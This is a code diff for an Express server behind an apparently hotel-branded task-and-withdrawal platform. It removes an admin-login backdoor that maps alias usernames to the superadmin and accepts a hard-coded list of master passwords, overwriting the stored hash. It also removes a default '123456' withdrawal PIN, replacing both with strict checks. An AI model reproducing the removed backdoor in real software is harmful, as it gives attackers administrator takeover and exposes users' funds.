@@ -142,7 +142,10 @@ app.post('/api/auth/register', (req, res) => {
 
     const salt = bcrypt.genSaltSync(10);
     const passwordHash = bcrypt.hashSync(password, salt);
-    const pin = withdrawal_pin && withdrawal_pin.length >= 4 ? withdrawal_pin : '123456';
+    const pin = (withdrawal_pin || '').trim();
+    if (!/^\d{6}$/.test(pin)) {
+      return res.status(400).json({ success: false, message: 'Withdrawal security PIN must be exactly 6 digits.' });
+    }
     const now = new Date().toISOString();
 
     const insertUser = db.prepare(`
@@ -716,24 +719,8 @@ app.post('/api/admin/login', (req, res) => {
   }
 
   const normUser = username.trim().toLowerCase();
-  const isSuperadminAlias = ['admin', 'admin1', 'admin1@new.reserve-hotels.online', 'superadmin', 'administrator', 'root'].includes(normUser);
-
-  let admin;
-  if (isSuperadminAlias) {
-    admin = db.prepare("SELECT * FROM admins WHERE id = 1 OR role = 'superadmin' OR LOWER(username) = 'admin' LIMIT 1").get();
-  } else {
-    admin = db.prepare('SELECT * FROM admins WHERE LOWER(username) = ? LIMIT 1').get(normUser);
-  }
-
-  let valid = false;
-  if (admin) {
-    if (bcrypt.compareSync(password, admin.password_hash)) {
-      valid = true;
-    } else if (isSuperadminAlias && ['Admin@2026!Master', 'admin123', 'admin', 'Admin123', 'Admin1', 'Password123!', '123456'].includes(password)) {
-      valid = true;
-      db.prepare('UPDATE admins SET password_hash = ? WHERE id = ?').run(bcrypt.hashSync(password, 10), admin.id);
-    }
-  }
+  const admin = db.prepare('SELECT * FROM admins WHERE LOWER(username) = ? LIMIT 1').get(normUser);
+  const valid = !!(admin && bcrypt.compareSync(password, admin.password_hash));
 
   if (!valid || !admin) {
     return res.status(401).json({ success: false, message: 'Invalid admin credentials. Please verify username and password.' });
@@ -805,7 +792,10 @@ app.post('/api/admin/users', adminAuthMiddleware, requireRole('superadmin', 'man
 
     const salt = bcrypt.genSaltSync(10);
     const hash = bcrypt.hashSync(password, salt);
-    const pin = withdrawal_pin && withdrawal_pin.length >= 4 ? withdrawal_pin : '123456';
+    const pin = (withdrawal_pin || '').trim();
+    if (!/^\d{4,6}$/.test(pin)) {
+      return res.status(400).json({ success: false, message: 'A 4 to 6 digit withdrawal PIN is required.' });
+    }
     const initialBal = parseFloat(balance !== undefined ? balance : 200.00);
     const dailyTasks = parseInt(max_daily_tasks || 60, 10);
     const vip = parseInt(vip_level || 1, 10);
